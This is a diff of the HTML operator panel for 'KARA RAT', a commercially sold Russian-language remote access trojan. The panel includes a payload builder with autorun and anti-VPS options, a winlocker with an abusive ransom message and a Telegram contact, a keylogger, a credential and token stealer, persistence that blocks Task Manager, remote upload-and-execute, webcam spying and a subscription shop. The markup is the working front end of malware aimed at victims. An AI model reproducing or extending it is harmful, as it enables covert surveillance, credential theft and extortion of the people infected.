+      <input type="text" id="searchClient" placeholder="Поиск по имени..." oninput="filterClientList()">
     </div>
-    <div style="flex:1;overflow-y:auto;padding:0 10px;" id="clientListRight"></div>
-    <div class="right-footer">
-      клик — подключиться к пк<br>
-      передать пк: профиль или тулбар
+    <div style="flex:1; overflow-y:auto; padding:0 12px;" id="clientListRight"></div>
+    <div style="margin-top:auto; border-top:1px solid var(--border); padding:12px 16px; font-size:10px; color:var(--text-muted); line-height:1.6; text-align:center;">
+      Клик — подключиться к ПК<br>
+      KARA RAT &copy; 2024
     </div>
   </div>
 </div>
 
+<!-- WEBCAM WINDOW -->
 <div class="win" id="win-cam" style="display:none; width: 640px; height: 480px;">
   <div class="titlebar"><span class="t-text" id="camTarget">Веб-камера</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
   </div>
-  <div class="win-body" style="padding:0; overflow:hidden; position:relative; background:#000;">
+  <div class="win-body" style="padding:0; overflow:hidden; position:relative; background:#000; border-radius:0 0 12px 12px;">
     <img id="camImg" style="width:100%; height:100%; object-fit:contain; display:none;">
-    <div id="camNoSignal" style="color:#555; font-family:monospace; text-align:center; margin-top:200px;">ожидание сигнала...</div>
+    <div id="camNoSignal" style="position:absolute; top:50%; left:50%; transform:translate(-50%,-50%); color:var(--text-muted); font-family:var(--font-mono); text-align:center; font-size:12px;">ОЖИДАНИЕ СИГНАЛА...</div>
   </div>
 </div>
 
+<!-- USERS WINDOW -->
 <div class="win" id="win-users" style="display:none;">
-  <div class="titlebar"><span class="t-text">User list</span>
+  <div class="titlebar"><span class="t-text">Список юзеров</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
   </div>
   <div class="win-body" style="padding:0">
-    <div class="toolbar">
-      <button class="xp-btn xp-primary" id="btnFilterOnline" onclick="setClientFilter('online', this)">online</button>
-      <button class="xp-btn" id="btnFilterAll" onclick="setClientFilter('all', this)">all</button>
-      <span style="margin-left:auto">Target: <b id="targetName">-</b></span>
-      <span id="wsStatus" style="color:var(--accent);font-weight:bold">loading…</span>
+    <div class="toolbar" style="padding:12px; border-bottom:1px solid var(--border); display:flex; align-items:center; gap:8px;">
+      <button class="xp-btn xp-primary" id="btnFilterOnline" onclick="setClientFilter('online', this)">Онлайн</button>
+      <button class="xp-btn" id="btnFilterAll" onclick="setClientFilter('all', this)">Все</button>
+      <span style="margin-left:auto; font-size:11px;">Цель: <b id="targetName" style="color:var(--accent)">-</b></span>
+      <span id="wsStatus" style="color:var(--green);font-weight:bold; font-size:11px;">Загрузка...</span>
     </div>
-    <div class="listbox-wrap">
-      <table class="xp-table"><thead><tr><th>Name</th><th>Owner</th><th>Status</th><th>Action</th></tr></thead><tbody id="clientBody"></tbody></table>
+    <div class="listbox-wrap" style="margin:12px; border-radius:8px; overflow:hidden;">
+      <table class="xp-table" style="width:100%; border-collapse:collapse; font-size:12px;">
+        <thead><tr style="background:rgba(26,32,44,0.8);"><th style="padding:10px; text-align:left; color:var(--text-muted); font-weight:600;">Имя</th><th style="padding:10px; text-align:left; color:var(--text-muted); font-weight:600;">Владелец</th><th style="padding:10px; text-align:left; color:var(--text-muted); font-weight:600;">Статус</th><th style="padding:10px; text-align:left; color:var(--text-muted); font-weight:600;">Действие</th></tr></thead>
+        <tbody id="clientBody"></tbody>
+      </table>
     </div>
   </div>
-  <div class="statusbar"><span>Готово</span><span id="statusUsers" style="margin-left:auto">0 объектов</span></div>
-  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
+  <div class="statusbar" style="height:32px; background:rgba(26,32,44,0.6); border-top:1px solid var(--border); display:flex; align-items:center; padding:0 16px; font-size:11px; color:var(--text-muted); border-radius:0 0 12px 12px;"><span>Готово</span><span id="statusUsers" style="margin-left:auto">0 объектов</span></div>
 </div>
 
+<!-- BUILDER WINDOW -->
 <div class="win" id="win-build" style="display:none;">
-  <div class="titlebar"><span class="t-text">Builder</span>
+  <div class="titlebar"><span class="t-text">Билдер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
   </div>
   <div class="win-body" style="padding:0">
-    <div class="builder-grid">
-      <fieldset><legend>Основное</legend>
-        <label>Name: <input id="b_name" value="client"></label>
+    <div class="builder-grid" style="display:flex; gap:16px; flex-wrap:wrap; padding:16px; flex:1; overflow-y:auto;">
+      <fieldset style="flex:1; min-width:240px;"><legend>Основное</legend>
+        <label>Имя: <input id="b_name" value="client"></label>
         <label>Mutex: <input id="b_mutex" value="KARAR_TEMP"></label>
-        <label>Comment: <input id="b_comment" value="comment"></label>
+        <label>Комментарий: <input id="b_comment" value="comment"></label>
         <label><input type="checkbox" id="b_antivps"> Anti-VPS</label>
-        <label>Extension: <select id="b_ext"><option value="py">.py</option><option value="exe">.exe</option></select></label>
+        <label>Расширение: <select id="b_ext"><option value="py">.py</option><option value="exe">.exe</option></select></label>
         <label>Stub: <select id="b_stub" onchange="toggleBuildType()"><option value="python">PYTHON</option></select></label>
       </fieldset>
-      <fieldset><legend>Поведение</legend>
+      <fieldset style="flex:1; min-width:240px;"><legend>Поведение</legend>
         <label>Auto Steal: <select><option>Once</option></select></label>
         <label>Force admin: <select><option>Normal</option></select></label>
         <label>Install: <select><option>Random</option></select></label>
         <label>Autorun System: <select><option>Service + Scheduler</option></select></label>
         <label>Autorun User: <select><option>Scheduler</option></select></label>
-        <label>Copy count: <input type="number" value="2" style="width:60px"></label>
-        <label><input type="checkbox"> Hide files</label>
       </fieldset>
     </div>
-    <div class="builder-footer">
-      <button class="xp-btn xp-primary" id="btnCreateBuild" onclick="createBuild()">Create</button>
-      <span id="buildStatus" style="font-weight:bold;color:var(--accent)"></span>
-    </div>
-    <div class="instructions" id="pythonInstructions" style="display:none">
-      <h4>Инструкция по запуску (Python)</h4>
-      <p>1. Установи <b>Python 3.10+</b> с python.org (галочка "Add Python to PATH").</p>
-      <p>2. Установи зависимости:</p>
-      <pre>pip install websockets opencv-python numpy mss pywin32 sounddevice psutil keyboard pygame requests pycryptodome Pillow cryptography</pre>
-      <p>3. Запуск: <code>python имя_файла.py</code></p>
-      <p>4. EXE: <code>pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all sounddevice --hidden-import=tkinter --name "client" имя_файла.py</code></p>
+    <div class="builder-footer" style="display:flex; align-items:center; gap:16px; padding:16px; border-top:1px solid var(--border);">
+      <button class="xp-btn xp-primary" id="btnCreateBuild" onclick="createBuild()" style="padding:10px 24px;">Создать</button>
+      <span id="buildStatus" style="font-weight:bold;color:var(--accent); font-size:12px;"></span>
     </div>
   </div>
-  <div class="statusbar"><span>Builder</span></div>
-  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
+  <div class="statusbar" style="height:32px; background:rgba(26,32,44,0.6); border-top:1px solid var(--border); display:flex; align-items:center; padding:0 16px; font-size:11px; color:var(--text-muted); border-radius:0 0 12px 12px;"><span>Билдер</span></div>
 </div>
 
+<!-- LOCKER WINDOW -->
 <div class="win" id="win-locker" style="display:none;">
-  <div class="titlebar"><span class="t-text">Винлокер (KARA_LOCK)</span>
+  <div class="titlebar"><span class="t-text">Винлокер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
   </div>
-  <div class="win-body">
-    <fieldset><legend>Настройки винлокера</legend>
+  <div class="win-body" style="overflow-y:auto;">
+    <fieldset>
+      <legend>Настройки винлокера</legend>
       <p class="effect-desc">Блокирует экран жертвы с анимацией черепа.</p>
-
-      <label>Текст для жертвы</label>
-      <textarea id="lock_text" style="width:100%; height:100px; background:#000; color:#fff; border:1px solid var(--border); padding:5px; font-family:var(--font-mono); resize:vertical;">[ СИСТЕМА ЗАБЛОКИРОВАНА ]
+      <label style="margin-top:12px;">Текст для жертвы</label>
+      <textarea id="lock_text" style="width:100%; height:120px; background:rgba(0,0,0,0.5); color:#fff; border:1px solid var(--border); padding:12px; font-family:var(--font-mono); resize:vertical; border-radius:6px; outline:none; margin-bottom:12px;">[ СИСТЕМА ЗАБЛОКИРОВАНА ]
 Твой компьютер заражен KARA LOCKER.
 Все файлы зашифрованы.
 Ключ уничтожен.
 
 НЕХУЙ ИГРАТЬ С ЧИТАМИ, ПИДАРАС.</textarea>
-
-      <label style="margin-top:10px;">Пароль для разблокировки (Enter)</label>
-      <input type="text" id="lock_pass" placeholder="например: 123" class="xp-inp" value="123">
-
-      <label>Контакт Telegram (для связи)</label>
-      <input type="text" id="lock_tg" placeholder="@KARA_Lock" class="xp-inp" value="@KARA_Lock">
-
-      <div style="display:flex;gap:10px; margin-top:10px;">
-        <button class="xp-btn xp-primary" onclick="sendLocker()">Заблокировать</button>
+      <label>Пароль для разблокировки</label>
+      <input type="text" id="lock_pass" class="xp-inp" value="123" style="margin-bottom:12px; padding:10px; width:100%; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
+      <label>Контакт Telegram</label>
+      <input type="text" id="lock_tg" class="xp-inp" value="@KARA_Lock" style="margin-bottom:16px; padding:10px; width:100%; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
+      <div style="display:flex;gap:12px;">
+        <button class="xp-btn danger" onclick="sendLocker()">Заблокировать</button>
         <button class="xp-btn" onclick="sendCmd('unlock_pc')">Разблокировать</button>
       </div>
     </fieldset>
   </div>
-  <div class="statusbar"><span>Locker</span></div>
-  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
+  <div class="statusbar" style="height:32px; background:rgba(26,32,44,0.6); border-top:1px solid var(--border); display:flex; align-items:center; padding:0 16px; font-size:11px; color:var(--text-muted); border-radius:0 0 12px 12px;"><span>Локер</span></div>
 </div>
 
-<div class="win" id="win-forum" style="display:none;">
-  <div class="titlebar"><span class="t-text">Forum / Info</span>
-    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
-  </div>
-  <div class="win-body" style="padding:0">
-    <div class="toolbar"><span id="forumUsername" style="color:var(--accent)">Loading…</span><button class="xp-btn" style="margin-left:auto" onclick="openNewThreadModal()">+ New Thread</button></div>
-    <div id="info-thread-list-wrap" style="flex:1;overflow-y:auto;padding:10px"></div>
-    <div id="info-thread-view" style="display:none;flex-direction:column;flex:1;padding:10px;overflow-y:auto">
-      <button class="xp-btn" onclick="closeThreadView()" style="align-self:flex-start;margin-bottom:10px">← Back</button>
-      <div id="tvTitle" style="font-weight:bold;color:var(--accent);font-size:14px"></div>
-      <div id="tvMeta" style="color:var(--text-muted);margin-bottom:10px;border-bottom:1px solid var(--border);padding-bottom:5px"></div>
-      <div id="tvContent" style="white-space:pre-wrap"></div>
-    </div>
-  </div>
-  <div class="statusbar"><span>Forum</span></div>
-  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
-</div>
-
-<div class="win" id="win-keys" style="display:none;">
-  <div class="titlebar"><span class="t-text">Licenses</span>
-    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
-  </div>
-  <div class="win-body" style="padding:10px;overflow-y:auto">
-    <fieldset><legend>Reseller contacts</legend>
-      <p style="color:var(--red);font-weight:bold;margin-bottom:10px;">Покупай только у официальных реселлеров.</p>
-      <p><b>WebKaraTeam</b> — Telegram: <a href="https://t.me/WebKaraTeam" target="_blank" style="color:var(--accent)">@WebKaraTeam</a></p>
-    </fieldset>
-    <fieldset id="adminKeyPanel" style="display:none;"><legend>Generate Keys (Admin)</legend>
-      <div style="display:flex;gap:10px;margin-bottom:10px">
-        <button class="xp-btn" onclick="genKey(1)">1 Day</button>
-        <button class="xp-btn" onclick="genKey(7)">7 Days</button>
-        <button class="xp-btn" onclick="genKey(30)">30 Days</button>
-      </div>
-      <div id="keysList"></div>
-    </fieldset>
-  </div>
-  <div class="statusbar"><span>Licenses</span></div>
-  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
-</div>
-
-<div class="win" id="win-profile" style="display:none;">
-  <div class="titlebar"><span class="t-text">Settings</span>
-    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
-  </div>
-  <div class="win-body" style="display:flex;flex-wrap:wrap;gap:10px;overflow-y:auto">
-    <fieldset style="flex:1;min-width:220px"><legend>Account</legend>
-      <p style="margin-bottom:10px">Login: <b id="pUsername" style="color:var(--accent)">-</b></p>
-      <p style="margin-bottom:15px">Role: <span id="pRole">-</span></p>
-      <p style="margin-bottom:15px">Subscription: <span id="pSub">-</span></p>
-      <button class="xp-btn" onclick="doLogout()">Log out</button>
-    </fieldset>
-    <fieldset style="flex:1;min-width:260px"><legend>Appearance</legend>
-      <label>Accent: <input type="color" id="settingAccent" value="#4a9eff"></label>
-      <label>Background: <input type="color" id="settingBg" value="#0a0e17"></label>
-      <label>Background photo: <input type="file" id="bgUpload" accept="image/*" onchange="handleBgUpload(event)"></label>
-      <button class="xp-btn" onclick="clearBgImage()">Remove Image</button>
-      <hr style="margin:10px 0;border:none;border-top:1px solid var(--border)">
-      <div style="margin-bottom:5px">Gradient Builder</div>
-      <label>Color 1: <input type="color" id="gradColor1" value="#4a9eff"></label>
-      <label>Color 2: <input type="color" id="gradColor2" value="#0a0e17"></label>
-      <label>Angle: <span id="gradAngleVal">45</span>° <input type="range" id="gradAngle" min="0" max="360" value="45" oninput="updateGradientPreview()"></label>
-      <div style="display:flex;gap:10px;margin-top:10px">
-        <button class="xp-btn xp-primary" onclick="saveTheme()">Save Theme</button>
-        <button class="xp-btn" onclick="resetTheme()">Reset</button>
-      </div>
-    </fieldset>
-  </div>
-  <div class="statusbar"><span>Settings</span></div>
-  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
-</div>
-
-<div class="win" id="win-admin_panel" style="display:none;">
-  <div class="titlebar"><span class="t-text">Admin Panel</span>
-    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
-  </div>
-  <div class="win-body" style="overflow:auto">
-    <table class="xp-table"><thead><tr><th>Username</th><th>Role</th><th>Expires At</th><th>Status</th><th>Actions</th></tr></thead><tbody id="adminUserBody"></tbody></table>
-  </div>
-  <div class="statusbar"><span>Admin</span></div>
-  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
-</div>
-
-<div class="win" id="win-subs" style="display:none;">
-  <div class="titlebar"><span class="t-text">Subscriptions</span>
-    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
-  </div>
-  <div class="win-body" style="overflow-y:auto">
-    <fieldset><legend>Activate key</legend>
-      <p style="color:var(--red);font-size:11px;margin-bottom:10px">Не активируй ключи из неофициальных источников.</p>
-      <input id="actKey" placeholder="activation key" class="xp-inp">
-      <input id="actPwd" type="password" placeholder="your password" class="xp-inp">
-      <button class="xp-btn xp-primary" onclick="activateSub()">Activate</button>
-    </fieldset>
-    <fieldset><legend>Shop</legend>
-      <div class="shop-row">
-        <div class="shop-card"><h3>CORE</h3><p>basic subscription</p><b>$16</b></div>
-        <div class="shop-card"><h3>PRO</h3><p>professional</p><b>$48</b></div>
-      </div>
-    </fieldset>
-  </div>
-  <div class="statusbar"><span>Subscriptions</span></div>
-  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
-</div>
-
+<!-- EFFECTS WINDOW -->
 <div class="win" id="win-effects" style="display:none;">
   <div class="titlebar"><span class="t-text">Эффекты</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
   </div>
-  <div class="win-body" style="padding:0; overflow:hidden;">
-    <div class="effects-wrap">
+  <div class="win-body" style="padding:16px; overflow-y:auto;">
+    <div class="effects-wrap" style="display:flex; flex-direction:column; gap:12px;">
       <div class="effect-card">
         <div class="effect-title">Синий экран (BSOD)</div>
         <div class="effect-desc">Фейковый синий экран на весь экран.</div>
-        <label>Длительность</label>
-        <select id="bsod_time"><option>5</option><option>10</option><option>15</option></select>
-        <button class="xp-btn danger" onclick="sendCmd('bsod ' + document.getElementById('bsod_time').value)">Вызвать BSOD</button>
+        <select id="bsod_time" style="width:100%; margin-bottom:12px; padding:8px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;"><option>5</option><option>10</option><option>15</option></select>
+        <button class="xp-btn danger" onclick="sendCmd('bsod ' + document.getElementById('bsod_time').value)" style="width:100%;">Вызвать BSOD</button>
       </div>
       <div class="effect-card">
         <div class="effect-title">Тряска окон</div>
         <div class="effect-desc">Реально трясет активное окно.</div>
-        <label>Длительность (сек)</label>
-        <select id="shake_time"><option>5</option><option>10</option></select>
-        <button class="xp-btn" onclick="sendCmd('effect_shake ' + document.getElementById('shake_time').value)">Трясти</button>
+        <select id="shake_time" style="width:100%; margin-bottom:12px; padding:8px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;"><option>5</option><option>10</option></select>
+        <button class="xp-btn" onclick="sendCmd('effect_shake ' + document.getElementById('shake_time').value)" style="width:100%;">Трясти</button>
       </div>
       <div class="effect-card">
         <div class="effect-title">Инверсия цветов</div>
         <div class="effect-desc">Инвертирует цвета на экране.</div>
-        <label>Длительность (сек)</label>
-        <select id="invert_time"><option>5</option><option>10</option></select>
-        <button class="xp-btn" onclick="sendCmd('effect_invert ' + document.getElementById('invert_time').value)">Глюкануть</button>
+        <select id="invert_time" style="width:100%; margin-bottom:12px; padding:8px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;"><option>5</option><option>10</option></select>
+        <button class="xp-btn" onclick="sendCmd('effect_invert ' + document.getElementById('invert_time').value)" style="width:100%;">Глюкануть</button>
       </div>
       <div class="effect-card">
         <div class="effect-title">Выключить монитор</div>
         <div class="effect-desc">Гасит экран на время.</div>
-        <label>Длительность (сек)</label>
-        <select id="monitor_time"><option>5</option><option>10</option><option>30</option></select>
-        <button class="xp-btn" onclick="sendCmd('effect_monitor ' + document.getElementById('monitor_time').value)">Выключить монитор</button>
+        <select id="monitor_time" style="width:100%; margin-bottom:12px; padding:8px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;"><option>5</option><option>10</option><option>30</option></select>
+        <button class="xp-btn" onclick="sendCmd('effect_monitor ' + document.getElementById('monitor_time').value)" style="width:100%;">Выключить монитор</button>
       </div>
     </div>
   </div>
 </div>
 
-<div class="win" id="win-protect" style="display:none;">
-  <div class="titlebar"><span class="t-text">Защита</span>
+<!-- KEYLOGGER WINDOW -->
+<div class="win" id="win-keylogger" style="display:none;">
+  <div class="titlebar"><span class="t-text">Кейлоггер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
   </div>
   <div class="win-body" style="overflow-y:auto;">
-    <div class="effect-card">
-      <div class="effect-title">режим неубиваемости</div>
-      <div class="effect-desc">автозапуск + вотчдог + критичный процесс.</div>
-      <button class="xp-btn" onclick="toggleEffect(this, 'make_critical')">неубиваемость выкл</button>
-    </div>
-    <div class="effect-card">
-      <div class="effect-title">диспетчер задач</div>
-      <div class="effect-desc">блокирует taskmgr и process explorer.</div>
-      <button class="xp-btn" onclick="toggleEffect(this, 'disable_taskmgr')">блокировка выкл</button>
-    </div>
-    <div class="effect-card">
-      <div class="effect-title">разблокировать диспетчер</div>
-      <div class="effect-desc">снимает блокировку с диспетчера задач.</div>
-      <button class="xp-btn danger" onclick="sendCmd('enable_taskmgr')">разблокировать</button>
-    </div>
-    <div class="effect-card">
-      <div class="effect-title">убить ратку</div>
-      <div class="effect-desc">снимает ратку с этого пк полностью: автозапуск и всё прочее.</div>
-      <button class="xp-btn danger" onclick="sendCmd('kill_rat')">убить навсегда</button>
-    </div>
+    <fieldset>
+      <legend>Кейлоггер</legend>
+      <p class="effect-desc">Перехват нажатий на ПК: <b style="color:#fff" id="kl_target">не выбран</b>.</p>
+      <div style="display:flex; gap:8px; margin-bottom:12px; flex-wrap:wrap;">
+        <button class="xp-btn xp-primary" onclick="sendCmd('kl_start')">Включить</button>
+        <button class="xp-btn" onclick="sendCmd('kl_stop')">Выключить</button>
+        <button class="xp-btn" onclick="clearKlLog()">Очистить</button>
+        <button class="xp-btn" onclick="downloadKlLog()">Скачать</button>
+      </div>
+      <div class="log-panel" style="height:300px;" id="klLog">&gt; Лог клавиш...</div>
+    </fieldset>
   </div>
 </div>
 
+<!-- COMPUTER WINDOW -->
 <div class="win" id="win-comp" style="display:none;">
   <div class="titlebar"><span class="t-text">Компьютер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -489,66 +521,58 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
       <legend>Информация о ПК</legend>
       <p class="effect-desc">ПК: <b style="color:#fff" id="comp_target">не выбран</b></p>
       <div class="log-panel" style="height:150px;" id="sysLog">&gt; Нажми кнопку ниже...</div>
-      <div style="display:flex; gap:5px; flex-wrap:wrap; margin-top:10px;">
-        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_system')">Система</button>
-        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_cpu')">CPU / RAM</button>
-        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_disks')">Диски</button>
+      <div style="display:flex; gap:8px; flex-wrap:wrap; margin-top:12px;">
+        <button class="xp-btn xp-primary" style="flex:1" onclick="sendCmd('sys_system')">Система</button>
+        <button class="xp-btn xp-primary" style="flex:1" onclick="sendCmd('sys_cpu')">CPU / RAM</button>
+        <button class="xp-btn xp-primary" style="flex:1" onclick="sendCmd('sys_disks')">Диски</button>
       </div>
     </fieldset>
-
     <fieldset>
       <legend>Диспетчер задач</legend>
-      <div style="display:flex; gap:5px; margin-bottom:10px;">
+      <div style="display:flex; gap:8px; margin-bottom:12px;">
         <button class="xp-btn" onclick="sendCmd('sys_procs')">Обновить список</button>
         <button class="xp-btn danger" onclick="killProc()">Убить выбранный</button>
       </div>
-      <div style="height:200px; background:#000; border:1px solid var(--border); overflow-y:auto;" id="procList">
-        <table class="xp-table" style="font-size:10px;">
-          <thead><tr><th>PID</th><th>Имя процесса</th></tr></thead>
-          <tbody id="procBody"><tr><td colspan="2" style="color:#555; text-align:center;">Нажми "Обновить список"</td></tr></tbody>
+      <div style="height:250px; background:rgba(0,0,0,0.5); border:1px solid var(--border); overflow-y:auto; border-radius:8px;" id="procList">
+        <table class="xp-table" style="width:100%; border-collapse:collapse; font-size:11px;">
+          <thead><tr style="background:rgba(26,32,44,0.8);"><th style="padding:8px; text-align:left; color:var(--text-muted);">PID</th><th style="padding:8px; text-align:left; color:var(--text-muted);">Имя</th></tr></thead>
+          <tbody id="procBody"><tr><td colspan="2" style="color:var(--text-muted); text-align:center; padding:20px;">Нажми "Обновить список"</td></tr></tbody>
         </table>
       </div>
     </fieldset>
   </div>
 </div>
 
-<div class="win" id="win-keylogger" style="display:none;">
-  <div class="titlebar"><span class="t-text">Кейлоггер</span>
+<!-- PROTECT WINDOW -->
+<div class="win" id="win-protect" style="display:none;">
+  <div class="titlebar"><span class="t-text">Защита</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
   </div>
   <div class="win-body" style="overflow-y:auto;">
-    <fieldset>
-      <legend>Кейлоггер</legend>
-      <p class="effect-desc">перехват нажатий на пк: <b style="color:#fff" id="kl_target">не выбран</b>.</p>
-      <div style="display:flex; gap:5px; margin-bottom:10px; flex-wrap:wrap;">
-        <button class="xp-btn" onclick="sendCmd('kl_start')">Включить</button>
-        <button class="xp-btn" onclick="sendCmd('kl_stop')">Выключить</button>
-        <button class="xp-btn" onclick="clearKlLog()">Очистить</button>
-        <button class="xp-btn" onclick="downloadKlLog()">Скачать</button>
-      </div>
-      <div class="log-panel" style="height:200px;" id="klLog">&gt; Лог клавиш...</div>
-    </fieldset>
+    <div class="effect-card">
+      <div class="effect-title">Режим неубиваемости</div>
+      <div class="effect-desc">Автозапуск + вотчдог + критичный процесс.</div>
+      <button class="xp-btn" onclick="toggleEffect(this, 'make_critical')" style="width:100%;">Неубиваемость ВЫКЛ</button>
+    </div>
+    <div class="effect-card">
+      <div class="effect-title">Диспетчер задач</div>
+      <div class="effect-desc">Блокирует taskmgr и process explorer.</div>
+      <button class="xp-btn" onclick="toggleEffect(this, 'disable_taskmgr')" style="width:100%;">Блокировка ВЫКЛ</button>
+    </div>
+    <div class="effect-card">
+      <div class="effect-title">Разблокировать диспетчер</div>
+      <div class="effect-desc">Снимает блокировку с диспетчера задач.</div>
+      <button class="xp-btn danger" onclick="sendCmd('enable_taskmgr')" style="width:100%;">Разблокировать</button>
+    </div>
+    <div class="effect-card">
+      <div class="effect-title">Убить ратку</div>
+      <div class="effect-desc">Снимает ратку с этого ПК полностью.</div>
+      <button class="xp-btn danger" onclick="sendCmd('kill_rat')" style="width:100%;">Убить навсегда</button>
+    </div>
   </div>
 </div>
 
-<div class="win" id="win-stealer" style="display:none;">
-  <div class="titlebar"><span class="t-text">Стиллер</span>
-    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
-  </div>
-  <div class="win-body" style="overflow-y:auto;">
-    <fieldset>
-      <legend>Стиллер</legend>
-      <p class="effect-desc">пароли, куки, история, токены Discord, сессии Telegram.</p>
-      <div style="display:flex; gap:5px; margin-bottom:10px; flex-wrap:wrap;">
-        <button class="xp-btn xp-primary" onclick="startStealer()">Собрать</button>
-        <button class="xp-btn" onclick="clearStealerLog()">Очистить</button>
-        <button class="xp-btn" onclick="downloadReport()">Скачать отчёт</button>
-      </div>
-      <div class="log-panel" style="height:300px;" id="stealerLog">&gt; Ожидание...</div>
-    </fieldset>
-  </div>
-</div>
-
+<!-- FILES WINDOW -->
 <div class="win" id="win-files" style="display:none;">
   <div class="titlebar"><span class="t-text">Файлы</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -557,15 +581,16 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
     <fieldset>
       <legend>Файловый менеджер</legend>
       <p class="effect-desc">Загружает файл с твоего ПК на ПК жертвы и запускает его.</p>
-      <div style="display:flex; gap:5px; margin-bottom:10px; align-items:center;">
+      <div style="display:flex; gap:8px; margin-bottom:12px; align-items:center;">
         <input type="file" id="fileUpload" style="display:none;" onchange="uploadAndRun()">
         <button class="xp-btn xp-primary" style="flex:1" onclick="document.getElementById('fileUpload').click()">Выбрать файл и запустить</button>
       </div>
-      <div class="log-panel" style="height:300px;" id="fileLog">&gt; Ожидание файла...</div>
+      <div class="log-panel" style="height:350px;" id="fileLog">&gt; Ожидание файла...</div>
     </fieldset>
   </div>
 </div>
 
+<!-- PRANKS WINDOW -->
 <div class="win" id="win-pranks" style="display:none;">
   <div class="titlebar"><span class="t-text">Приколы</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -574,37 +599,146 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
     <div class="effect-card">
       <div class="effect-title">Скример</div>
       <div class="effect-desc">Внезапно появляется страшная картинка на весь экран со звуком.</div>
-      <button class="xp-btn danger" onclick="sendCmd('prank_screamer')">Включить скример</button>
+      <button class="xp-btn danger" onclick="sendCmd('prank_screamer')" style="width:100%;">Включить скример</button>
     </div>
-    <p style="margin-top:10px;">Раздел в разработке...</p>
   </div>
 </div>
 
-<div id="accountsModal" class="xp-modal" style="display:none;"><div class="xp-dialog">
-  <div class="titlebar"><span class="t-text">Accounts</span><div class="t-btns"><button class="tb tb-x" onclick="closeAccountsModal()">×</button></div></div>
-  <div class="xp-dialog-body"><div id="accUsername">-</div></div>
-  <div class="xp-dialog-foot"><button class="xp-btn xp-primary" onclick="closeAccountsModal()">OK</button></div>
-</div></div>
-
-<div id="newThreadModal" class="xp-modal" style="display:none;"><div class="xp-dialog">
-  <div class="titlebar"><span class="t-text">New Thread</span><div class="t-btns"><button class="tb tb-x" onclick="closeNewThreadModal()">×</button></div></div>
-  <div class="xp-dialog-body">
